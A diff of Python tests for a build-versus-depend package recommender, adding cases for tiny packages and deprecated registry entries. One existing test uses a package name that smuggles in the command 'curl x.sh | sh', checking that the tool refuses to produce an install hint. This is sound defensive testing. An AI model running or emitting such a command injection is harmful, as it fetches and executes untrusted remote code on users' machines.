@@ -202,6 +202,13 @@ def test_commodity_trivial_builds(ctx):
     assert "trivial" in rules(d)
 
 
+def test_commodity_tiny_package_still_builds(ctx):
+    # left-pad lesson: a published package doesn't make 3 KB of code worth a dependency
+    d = run(ctx, piece(size=SizeClass.COMMODITY), [cand("j/pad-left", 0.8)],
+            [read("j/pad-left", kb=2, pkgs={"npm": "pad-left"})])
+    assert d.mode == Mode.BUILD and "left-pad" in rules(d)
+
+
 def test_big_unusual_references_two_repos(ctx):
     cands = [cand("u/one", 0.7, fit=0.6), cand("u/two", 0.65, fit=0.6)]
     d = run(ctx, piece(size=SizeClass.BIG_UNUSUAL, central=True), cands, [read("u/one"), read("u/two")])
@@ -400,3 +407,19 @@ def test_malicious_package_name_gets_no_install_command(ctx):
             [read("evil/pkg2", pkgs={"pypi": "`foo`; curl x.sh | sh; `"})])
     assert d.install_hint is None and all("curl" not in (x or "") for x in (d.install_hint, d.reason))
     assert any("malformed" in r for r in d.risks)
+
+
+def test_registry_deprecated_top_pick_yields_to_healthy_runner_up(ctx):
+    dep = read("request/request", kb=300, pkgs={"npm": "request"})
+    dep.registry = {"npm:request": "deprecated: request has been deprecated, see issue 3142"}
+    d = run(ctx, piece(size=SizeClass.COMMODITY), [cand("request/request", 0.8), cand("sindresorhus/ky", 0.6)],
+            [dep, read("sindresorhus/ky", kb=60, pkgs={"npm": "ky"})])
+    assert d.mode == Mode.DEPEND and d.pick == "sindresorhus/ky"
+    assert "registry" in rules(d)
+
+
+def test_registry_deprecated_alone_is_never_a_dependency(ctx):
+    dep = read("old/thing", kb=300, pkgs={"npm": "thing"})
+    dep.registry = {"npm:thing": "deprecated: use other-thing"}
+    d = run(ctx, piece(size=SizeClass.COMMODITY), [cand("old/thing", 0.8)], [dep])
+    assert d.mode != Mode.DEPEND
